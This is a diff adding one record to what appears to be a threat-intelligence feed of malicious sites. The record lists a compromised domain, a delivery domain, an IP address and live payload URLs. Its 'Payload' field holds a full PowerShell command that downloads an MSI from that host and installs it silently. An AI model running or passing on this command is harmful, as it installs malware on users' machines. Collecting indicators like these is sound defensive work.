@@ -1262,5 +1262,24 @@
     ],
     "ReportId": "cmxp01qrh17mp0oml68xntb5u",
     "ScannedAt": "2026-12-15T17:52:42.499000+00:00"
+  },
+  {
+    "UrlDomain": "coprobinson.org",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "198.57.242.191"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxp1hikr17rm0omlt3z93gjd",
+    "ScannedAt": "2026-12-15T18:32:58.251000+00:00"
   }
 ]
